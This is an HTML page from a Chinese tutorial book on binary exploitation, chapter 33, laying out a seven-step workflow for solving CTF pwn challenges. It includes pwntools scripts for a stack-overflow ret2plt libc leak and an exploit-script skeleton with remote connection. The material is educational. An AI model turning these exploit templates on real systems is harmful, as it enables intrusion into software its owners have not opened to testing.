@@ -1,0 +1,322 @@
+<!DOCTYPE html>
+<html lang="zh-CN" data-theme="light">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>第 33 章 CTF 解题工作流 | 二进制程序分析与 Pwn 入门</title>
+<meta name="description" content="第 33 章 CTF 解题工作流 本章目标 ：掌握拿到一道 pwn 题后的标准动作序列，做到不慌、不跳步、每一步都有明确产出。 33.1 为什么要固定流程 pwn 题的难点很少来自「想不到那个巧妙技巧」，更多来自 跳过了一步就直接往下猜 ：没看保护就写 payload，没确认漏洞位置就开始构造 ROP，没对齐栈就怀疑 ">
+<link rel="stylesheet" href="../assets/style.css">
+</head>
+<body>
+<header class="topbar">
+  <button class="btn menu-btn" id="menuBtn" title="目录">☰</button>
+  <a class="brand" href="../index.html"><span class="logo">BP</span><span>二进制程序分析与 Pwn 入门</span></a>
+  <span class="spacer"></span>
+  <div class="searchbox">
+    <input id="searchInput" type="search" placeholder="搜索全书内容…" autocomplete="off">
+    <kbd>Ctrl K</kbd>
+  </div>
+  <a class="btn" href="../figures.html">图示</a>
+  <button class="btn" id="themeBtn" title="切换主题">☾</button>
+</header>
+
+<aside class="sidebar">
+<div class="side-part">开始之前</div>
+<a class="side-link" href="../part0-start/ch00-如何使用这本书.html"><span class="num">00</span>第 0 章 如何使用这本书</a>
+<div class="side-part">第一部分 二进制分析基础</div>
+<a class="side-link" href="../part1-basics/ch01-认识二进制程序.html"><span class="num">01</span>第 1 章 认识二进制程序</a>
+<a class="side-link" href="../part1-basics/ch02-ELF文件格式.html"><span class="num">02</span>第 2 章 ELF 文件格式</a>
+<a class="side-link" href="../part1-basics/ch03-二进制如何被加载.html"><span class="num">03</span>第 3 章 二进制是如何被加载的</a>
+<a class="side-link" href="../part1-basics/ch04-x86-64汇编入门.html"><span class="num">04</span>第 4 章 x86-64 汇编入门</a>
+<a class="side-link" href="../part1-basics/ch05-栈与栈帧.html"><span class="num">05</span>第 5 章 栈与栈帧</a>
+<a class="side-link" href="../part1-basics/ch06-安全编译选项.html"><span class="num">06</span>第 6 章 安全编译选项</a>
+<a class="side-link" href="../part1-basics/ch07-第一次动手分析.html"><span class="num">07</span>第 7 章 第一次动手分析</a>
+<div class="side-part">第二部分 二进制漏洞介绍</div>
+<a class="side-link" href="../part2-vulns/ch08-内存布局与内存安全.html"><span class="num">08</span>第 8 章 内存布局与内存安全</a>
+<a class="side-link" href="../part2-vulns/ch09-栈溢出.html"><span class="num">09</span>第 9 章 栈缓冲区溢出</a>
+<a class="side-link" href="../part2-vulns/ch10-堆漏洞.html"><span class="num">10</span>第 10 章 堆漏洞</a>
+<a class="side-link" href="../part2-vulns/ch11-整数溢出与回绕.html"><span class="num">11</span>第 11 章 整数溢出与回绕</a>
+<a class="side-link" href="../part2-vulns/ch12-指针与生命周期问题.html"><span class="num">12</span>第 12 章 指针与对象生命周期</a>
+<a class="side-link" href="../part2-vulns/ch13-越界访问与off-by-one.html"><span class="num">13</span>第 13 章 越界访问与 off-by-one</a>
+<a class="side-link" href="../part2-vulns/ch14-格式化字符串漏洞.html"><span class="num">14</span>第 14 章 格式化字符串漏洞</a>
+<a class="side-link" href="../part2-vulns/ch15-信息泄露.html"><span class="num">15</span>第 15 章 信息泄露</a>
+<a class="side-link" href="../part2-vulns/ch16-其他逻辑类漏洞.html"><span class="num">16</span>第 16 章 其他逻辑类漏洞</a>
+<div class="side-part">第三部分 漏洞利用</div>
+<a class="side-link" href="../part3-exploit/ch17-漏洞利用原理.html"><span class="num">17</span>第 17 章 漏洞利用的原理</a>
+<a class="side-link" href="../part3-exploit/ch18-ROP基础.html"><span class="num">18</span>第 18 章 ROP 基础</a>
+<a class="side-link" href="../part3-exploit/ch19-ret2libc与libc泄露.html"><span class="num">19</span>第 19 章 ret2libc 与 libc 泄露</a>
+<a class="side-link" href="../part3-exploit/ch20-GOT-PLT与ret2plt.html"><span class="num">20</span>第 20 章 GOT/PLT 与 ret2plt</a>
+<a class="side-link" href="../part3-exploit/ch21-格式化字符串漏洞利用.html"><span class="num">21</span>第 21 章 格式化字符串漏洞的利用</a>
+<a class="side-link" href="../part3-exploit/ch22-堆利用入门.html"><span class="num">22</span>第 22 章 堆利用入门</a>
+<a class="side-link" href="../part3-exploit/ch23-绕过保护.html"><span class="num">23</span>第 23 章 绕过保护机制</a>
+<a class="side-link" href="../part3-exploit/ch24-SROP与高级技巧.html"><span class="num">24</span>第 24 章 SROP 与进阶技巧</a>
+<a class="side-link" href="../part3-exploit/ch25-one_gadget与实战.html"><span class="num">25</span>第 25 章 one_gadget 与完整实战</a>
+<div class="side-part">第四部分 pwn 工具的使用</div>
+<a class="side-link" href="../part4-tools/ch26-静态分析工具.html"><span class="num">26</span>第 26 章 静态分析工具</a>
+<a class="side-link" href="../part4-tools/ch27-动态分析工具.html"><span class="num">27</span>第 27 章 动态分析工具</a>
+<a class="side-link" href="../part4-tools/ch28-Sanitizer与内存检测.html"><span class="num">28</span>第 28 章 Sanitizer 与内存检测</a>
+<a class="side-link" href="../part4-tools/ch29-模糊测试与自动发现.html"><span class="num">29</span>第 29 章 模糊测试与自动发现</a>
+<a class="side-link" href="../part4-tools/ch30-Pwntools使用.html"><span class="num">30</span>第 30 章 pwntools 使用</a>
+<a class="side-link" href="../part4-tools/ch31-环境搭建与工作流.html"><span class="num">31</span>第 31 章 环境搭建与工作流</a>
+<div class="side-part">第五部分 从入门到进阶</div>
+<a class="side-link" href="ch32-学习路线图.html"><span class="num">32</span>第 32 章 学习路线图</a>
+<a class="side-link active" href="ch33-CTF解题工作流.html"><span class="num">33</span>第 33 章 CTF 解题工作流</a>
+<a class="side-link" href="ch34-常用速查表.html"><span class="num">34</span>第 34 章 常用速查表</a>
+<a class="side-link" href="ch35-进阶方向与资源.html"><span class="num">35</span>第 35 章 进阶方向与学习资源</a>
+</aside>
+
+<div class="main">
+<div class="page">
+<main class="content">
+<h1 id="33-ctf">第 33 章 CTF 解题工作流</h1>
+<blockquote>
+<p><strong>本章目标</strong>：掌握拿到一道 pwn 题后的标准动作序列，做到不慌、不跳步、每一步都有明确产出。</p>
+</blockquote>
+<h2 id="331">33.1 为什么要固定流程</h2>
+<p>pwn 题的难点很少来自「想不到那个巧妙技巧」，更多来自<strong>跳过了一步就直接往下猜</strong>：没看保护就写 payload，没确认漏洞位置就开始构造 ROP，没对齐栈就怀疑 payload 错了。</p>
+<p>固定流程的意义在于：把「我现在该做什么」从思考问题变成执行问题。</p>
+<h2 id="332">33.2 标准七步</h2>
+<p><img alt="CTF 解题七步工作流" src="../images/41-ctf-solve-flow.svg" /></p>
+<p><strong>图 33-1 从拿到题到提交 flag 的七个步骤</strong></p>
+<h3 id="1">第 1 步：信息收集</h3>
+<div class="codehilite"><pre><span></span><code>$<span class="w"> </span>file<span class="w"> </span>./pwn
+$<span class="w"> </span>checksec<span class="w"> </span>--file<span class="o">=</span>./pwn
+$<span class="w"> </span>ldd<span class="w"> </span>./pwn
+$<span class="w"> </span>readelf<span class="w"> </span>-h<span class="w"> </span>./pwn<span class="w"> </span><span class="p">|</span><span class="w"> </span>head<span class="w"> </span>-20
+</code></pre></div>
+
+<p>要记下的事实：</p>
+<table>
+<thead>
+<tr>
+<th>事实</th>
+<th>从哪看</th>
+<th>影响</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>架构</td>
+<td>file / readelf</td>
+<td>x86-64 与 aarch64 的利用方式不同</td>
+</tr>
+<tr>
+<td>位数与端序</td>
+<td>file</td>
+<td>决定指针宽度与字节序</td>
+</tr>
+<tr>
+<td>NX</td>
+<td>checksec</td>
+<td>能否在栈上执行 shellcode</td>
+</tr>
+<tr>
+<td>PIE</td>
+<td>checksec</td>
+<td>是否需要泄露二进制基址</td>
+</tr>
+<tr>
+<td>Canary</td>
+<td>checksec</td>
+<td>是否需要先泄露 canary</td>
+</tr>
+<tr>
+<td>RELRO</td>
+<td>checksec</td>
+<td>能否覆写 GOT</td>
+</tr>
+<tr>
+<td>依赖库</td>
+<td>ldd</td>
+<td>用哪个版本的 libc 算偏移</td>
+</tr>
+</tbody>
+</table>
+<blockquote class="callout-tip">
+<p><strong>要点</strong>：checksec 输出里 RELRO 写着 Partial 意味着 GOT 可写，写着 Full 意味着不能靠改 GOT。</p>
+</blockquote>
+<h3 id="2">第 2 步：静态分析</h3>
+<p>用 objdump / Ghidra / IDA 找出：</p>
+<ul>
+<li>入口逻辑：程序读了多少输入、输入到哪里；</li>
+<li>危险函数：read / gets / system / printf / strcpy；</li>
+<li>关键变量：缓冲区大小、长度变量、指针；</li>
+<li>有没有明显的「给你 shell」的隐藏路径（有些题直接藏了 system 调用）。</li>
+</ul>
+<h3 id="3">第 3 步：动态分析</h3>
+<p>在 GDB 里确认静态分析得到的关键假设：</p>
+<div class="codehilite"><pre><span></span><code>(gdb) b *main
+(gdb) run
+(gdb) disas main
+(gdb) x/20gx $rbp-0x40      # 看栈上的缓冲区
+(gdb) p/x &amp;buf
+(gdb) info proc mappings
+</code></pre></div>
+
+<p>至少要确认三件事：<strong>输入确实写进了你怀疑的缓冲区</strong>、<strong>缓冲区距离返回地址有多远</strong>、<strong>你的输入不会提前被截断</strong>。</p>
+<h3 id="4">第 4 步：判断漏洞类型</h3>
+<p>把观察到的现象归到第二部分的某一类：</p>
+<table>
+<thead>
+<tr>
+<th>现象</th>
+<th>可能的漏洞</th>
+<th>对应章节</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>输入长于缓冲区后崩溃在 ret</td>
+<td>栈溢出</td>
+<td>第 9 章</td>
+</tr>
+<tr>
+<td>崩在 libc 的 free/malloc 里</td>
+<td>堆元数据破坏 / UAF</td>
+<td>第 10、22 章</td>
+</tr>
+<tr>
+<td>程序按你的输入打印出奇怪数字</td>
+<td>格式化字符串</td>
+<td>第 14 章</td>
+</tr>
+<tr>
+<td>崩在地址 0x0</td>
+<td>空指针解引用</td>
+<td>第 12 章</td>
+</tr>
+<tr>
+<td>输入长度检查形同虚设</td>
+<td>整数溢出 / 截断</td>
+<td>第 11 章</td>
+</tr>
+</tbody>
+</table>
+<h3 id="5">第 5 步：设计利用</h3>
+<p>动手前先写清楚三件事：</p>
+<ol>
+<li><strong>要达成什么</strong>：拿到 shell，还是泄露一个地址，还是任意写？</li>
+<li><strong>需要先拿到什么</strong>：canary？libc 地址？二进制基址？</li>
+<li><strong>拿到的顺序</strong>：泄露和利用能不能在一次交互里完成？如果不能，就拆成两轮。</li>
+</ol>
+<h3 id="6">第 6 步：本地验证</h3>
+<div class="codehilite"><pre><span></span><code><span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
+<span class="n">context</span><span class="o">.</span><span class="n">arch</span> <span class="o">=</span> <span class="s1">'amd64'</span>
+<span class="n">context</span><span class="o">.</span><span class="n">log_level</span> <span class="o">=</span> <span class="s1">'debug'</span>
+
+<span class="n">elf</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">'./pwn'</span><span class="p">)</span>
+<span class="n">libc</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">'./libc.so.6'</span><span class="p">)</span>
+
+<span class="n">offset</span> <span class="o">=</span> <span class="mi">72</span>                    <span class="c1"># 用 cyclic / cyclic_find 定位，不要手算</span>
+<span class="n">payload</span>  <span class="o">=</span> <span class="sa">b</span><span class="s1">'A'</span> <span class="o">*</span> <span class="n">offset</span>
+<span class="n">payload</span> <span class="o">+=</span> <span class="n">p64</span><span class="p">(</span><span class="n">elf</span><span class="o">.</span><span class="n">plt</span><span class="p">[</span><span class="s1">'puts'</span><span class="p">])</span>
+<span class="n">payload</span> <span class="o">+=</span> <span class="n">p64</span><span class="p">(</span><span class="n">elf</span><span class="o">.</span><span class="n">got</span><span class="p">[</span><span class="s1">'puts'</span><span class="p">])</span>
+<span class="n">payload</span> <span class="o">+=</span> <span class="n">p64</span><span class="p">(</span><span class="n">elf</span><span class="o">.</span><span class="n">symbols</span><span class="p">[</span><span class="s1">'main'</span><span class="p">])</span>
+
+<span class="n">p</span> <span class="o">=</span> <span class="n">process</span><span class="p">(</span><span class="s1">'./pwn'</span><span class="p">)</span>
+<span class="n">p</span><span class="o">.</span><span class="n">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">'name:'</span><span class="p">,</span> <span class="n">payload</span><span class="p">)</span>
+<span class="n">leaked</span> <span class="o">=</span> <span class="n">p</span><span class="o">.</span><span class="n">recvline</span><span class="p">()</span><span class="o">.</span><span class="n">strip</span><span class="p">()</span>
+<span class="n">libc</span><span class="o">.</span><span class="n">address</span> <span class="o">=</span> <span class="nb">int</span><span class="p">(</span><span class="n">leaked</span><span class="p">,</span> <span class="mi">16</span><span class="p">)</span> <span class="o">-</span> <span class="n">libc</span><span class="o">.</span><span class="n">symbols</span><span class="p">[</span><span class="s1">'puts'</span><span class="p">]</span>
+<span class="nb">print</span><span class="p">(</span><span class="nb">hex</span><span class="p">(</span><span class="n">libc</span><span class="o">.</span><span class="n">address</span><span class="p">))</span>
+</code></pre></div>
+
+<blockquote class="callout-tip">
+<p><strong>要点</strong>：context.log_level = 'debug' 是排查神器——它会打印你发送和接收的每一个字节。绝大多数「payload 没生效」的问题，看一眼日志就能定位。</p>
+</blockquote>
+<h3 id="7">第 7 步：远程提交</h3>
+<p>把本地脚本改成远程版：</p>
+<div class="codehilite"><pre><span></span><code>p = remote('host', port)
+p.sendlineafter(b'name:', payload)
+p.interactive()
+</code></pre></div>
+
+<p>远程常见差异：</p>
+<ul>
+<li><strong>libc 版本不同</strong>：必须用目标环境泄漏出的地址来算偏移，不能用本地 libc；</li>
+<li><strong>地址不同</strong>：PIE 和 ASLR 在远程同样生效，偏移逻辑不变；</li>
+<li><strong>交互协议不同</strong>：有的题先要读一行菜单再选择功能，别把顺序搞反；</li>
+<li><strong>需要先解出 flag 的前半段</strong>：有的题分两步给 flag。</li>
+</ul>
+<h2 id="333">33.3 卡住时的排查顺序</h2>
+<p>按这个顺序查，不要跳：</p>
+<ol>
+<li><strong>崩溃在哪？</strong> 用 gdb ./pwn，run 之后看 rip 停在哪。
+   - 停在 mov rbp, rsp 附近 → 偏移算错了；
+   - 停在 libc 里 → 栈没对齐，或 gadget 链断了；
+   - 停在 __stack_chk_fail → canary 被改或没写对；
+   - 停在 movaps → 典型的栈对齐问题，补一个 ret 试试。</li>
+<li><strong>payload 真的送进去了吗？</strong> 看 debug 日志的发送内容。</li>
+<li><strong>libc 基址算对了吗？</strong> 打印 hex(libc.address)，看看是不是一个合理的 0x7f 开头地址。</li>
+<li><strong>栈是否 16 字节对齐？</strong> 在调用 libc 函数前补一个 ret。</li>
+<li><strong>gadget 链是否连续？</strong> 用 ROPgadget --binary 确认每个地址真实存在且以 ret 结尾。</li>
+</ol>
+<h2 id="334">33.4 一个最小可用工作流模板</h2>
+<p>把它存下来，每道题改几个变量就能用：</p>
+<div class="codehilite"><pre><span></span><code><span class="c1"># exp.py —— pwn 题脚本骨架</span>
+<span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
+
+<span class="n">context</span><span class="o">.</span><span class="n">arch</span> <span class="o">=</span> <span class="s1">'amd64'</span>
+<span class="n">context</span><span class="o">.</span><span class="n">log_level</span> <span class="o">=</span> <span class="s1">'debug'</span>
+
+<span class="n">HOST</span><span class="p">,</span> <span class="n">PORT</span> <span class="o">=</span> <span class="s1">'127.0.0.1'</span><span class="p">,</span> <span class="mi">1337</span>
+
+<span class="n">elf</span>  <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">'./pwn'</span><span class="p">)</span>
+<span class="n">libc</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">'./libc.so.6'</span><span class="p">)</span>          <span class="c1"># 题目若提供</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">leak</span><span class="p">(</span><span class="n">addr</span><span class="p">,</span> <span class="n">last</span><span class="o">=</span><span class="s1">''</span><span class="p">):</span>
+    <span class="n">p</span> <span class="o">=</span> <span class="n">process</span><span class="p">(</span><span class="s1">'./pwn'</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">'name:'</span><span class="p">,</span> <span class="sa">b</span><span class="s1">'A'</span> <span class="o">*</span> <span class="n">offset</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="n">elf</span><span class="o">.</span><span class="n">plt</span><span class="p">[</span><span class="s1">'puts'</span><span class="p">])</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="n">addr</span><span class="p">)</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="n">elf</span><span class="o">.</span><span class="n">symbols</span><span class="p">[</span><span class="s1">'main'</span><span class="p">]))</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="n">last</span><span class="p">)</span>
+    <span class="k">return</span> <span class="n">p</span><span class="o">.</span><span class="n">recvline</span><span class="p">()</span><span class="o">.</span><span class="n">strip</span><span class="p">()</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">win</span><span class="p">():</span>
+    <span class="n">p</span> <span class="o">=</span> <span class="n">process</span><span class="p">(</span><span class="s1">'./pwn'</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">'name:'</span><span class="p">,</span> <span class="n">payload</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">interactive</span><span class="p">()</span>
+
+<span class="c1"># offset 由 cyclic_find(p.recv()) 实测得到</span>
+<span class="n">offset</span> <span class="o">=</span> <span class="mi">0</span>        <span class="c1"># 示意：换成你实测出来的偏移</span>
+<span class="n">payload</span> <span class="o">=</span> <span class="sa">b</span><span class="s1">'A'</span> <span class="o">*</span> <span class="n">offset</span>
+</code></pre></div>
+
+<h2 id="_1">本章小结</h2>
+<ul>
+<li>固定七步流程：信息收集 → 静态分析 → 动态分析 → 判断漏洞类型 → 设计利用 → 本地验证 → 远程提交。</li>
+<li>信息收集阶段必须记录：架构、NX、PIE、Canary、RELRO、依赖库，这六项决定后面所有选择。</li>
+<li>设计利用前先写清楚「要达成什么、需要什么、顺序如何」，很多题必须拆成两轮交互。</li>
+<li>卡住时按「崩溃位置 → 日志 → libc 基址 → 栈对齐 → gadget 链」的顺序排查，不要跳步。</li>
+<li>context.log_level = 'debug' 是最省时间的一行设置。</li>
+</ul>
+<h2 id="_2">动手实践</h2>
+<ol>
+<li>找一道栈溢出入门题，用本章流程走一遍完整流程，把每个步骤的命令记录到题解里。</li>
+<li>故意把 payload 的偏移写错，观察 GDB 停在什么位置，把这个崩溃特征写进你自己的排查清单。</li>
+<li>给你的脚本骨架补上远程连接分支，并在本地用 remote('127.0.0.1', 1337) 的形式测试一次。</li>
+<li>用 cyclic / cyclic_find 自动定位偏移，替换掉手算的偏移数字。</li>
+</ol>
+<div class="pager"><a class="prev" href="ch32-学习路线图.html"><small>上一章</small><b>第 32 章 学习路线图</b></a><a class="next" href="ch34-常用速查表.html"><small>下一章</small><b>第 34 章 常用速查表</b></a></div>
+</main>
+<nav class="toc-right">
+<div class="t-h">本页目录</div>
+<a class="lv2" href="#331">33.1 为什么要固定流程</a>
+<a class="lv2" href="#332">33.2 标准七步</a>
+<a class="lv3" href="#1">第 1 步：信息收集</a>
+<a class="lv3" href="#2">第 2 步：静态分析</a>
+<a class="lv3" href="#3">第 3 步：动态分析</a>
+<a class="lv3" href="#4">第 4 步：判断漏洞类型</a>
+<a class="lv3" href="#5">第 5 步：设计利用</a>
+<a class="lv3" href="#6">第 6 步：本地验证</a>
+<a class="lv3" href="#7">第 7 步：远程提交</a>
+<a class="lv2" href="#333">33.3 卡住时的排查顺序</a>
+<a class="lv2" href="#334">33.4 一个最小可用工作流模板</a>
+<a class="lv2" href="#_1">本章小结</a>
+<a class="lv2" href="#_2">动手实践</a>
+</nav>
+</div>
+</div>
+
+<div id="searchPanel"></div>
+<script>window.__SEARCH_INDEX__ = "../search-index.json";</script>
+<script src="../assets/app.js"></script>
+</body>
+</html>
